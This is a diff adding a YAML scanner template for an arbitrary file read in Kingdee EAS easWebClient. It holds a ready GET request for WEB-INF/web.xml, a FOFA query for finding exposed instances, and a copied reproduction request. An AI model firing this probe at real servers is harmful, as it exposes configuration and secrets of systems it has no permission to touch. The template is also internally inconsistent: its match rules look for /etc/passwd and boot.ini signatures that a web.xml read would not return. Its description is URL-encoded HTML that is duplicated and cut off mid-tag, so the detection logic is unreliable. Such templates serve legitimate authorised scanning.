@@ -1,0 +1,131 @@
+Id:
+VulnIde: 'vuln-Tss-5204'
+Name: '金蝶EASeasWebClient存在任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/easWebClient/deploy/client/ctrlhome/webapps/extweb/WEB-INF/web.xml'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/113.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】金蝶EASeasWebClient存在任意文件读取漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E金蝶EAS easWebClient存在任意文件读取漏洞%3C/h1%3E
+  %3Ch1%3E一、漏洞简介%3C/h1%3E
+  %3Cp%3E金蝶EAS easWebClient存在任意文件读取漏洞，攻击者可通过该漏洞获取敏感信息。%3C/p%3E
+  %3Ch1%3E二、影响版本%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3E金蝶EAS%3C/li%3E
+  %3C/ul%3E
+  %3Ch1%3E三、资产测绘%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3Efofaapp="Kingdee-EAS"%3C/li%3E
+  %3Cli%3E特征%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530749714242.png" alt="image"%3E%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240616/1718530749445751.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E四、漏洞复现%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /easWebClient/deploy/client/ctrlhome/webapps/extweb/WEB-INF/web.xml HTTP/1.1
+  Host: {hostname}
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/113.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh-HK;q=0.9,zh;q=0.8
+  Connection: close
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530749888446.png" alt="image"%3E%3C/p%3E
+  %3Cblockquote%3
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-7746）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107746
+  https://www.yuque.com/xiaokp7/ocvun2/sq2h98ykmkck20r6
+  https://www.yuque.com/xiaokp7/ocvun2/sq2h98ykmkck20r6%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718530749714242.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶EASeasWebClient存在任意文件读取漏洞
+    Description: |
+      【语料描述】金蝶EASeasWebClient存在任意文件读取漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E金蝶EAS easWebClient存在任意文件读取漏洞%3C/h1%3E
+      %3Ch1%3E一、漏洞简介%3C/h1%3E
+      %3Cp%3E金蝶EAS easWebClient存在任意文件读取漏洞，攻击者可通过该漏洞获取敏感信息。%3C/p%3E
+      %3Ch1%3E二、影响版本%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3E金蝶EAS%3C/li%3E
+      %3C/ul%3E
+      %3Ch1%3E三、资产测绘%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3Efofaapp="Kingdee-EAS"%3C/li%3E
+      %3Cli%3E特征%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530749714242.png" alt="image"%3E%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240616/1718530749445751.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E四、漏洞复现%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /easWebClient/deploy/client/ctrlhome/webapps/extweb/WEB-INF/web.xml HTTP/1.1
+      Host: {hostname}
+      Cache-Control: max-age=0
+      Upgrade-Insecure-Requests: 1
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/113.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh-HK;q=0.9,zh;q=0.8
+      Connection: close
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530749888446.png" alt="image"%3E%3C/p%3E
+      %3Cblockquote%3
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-7746）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-7746)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-7746). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
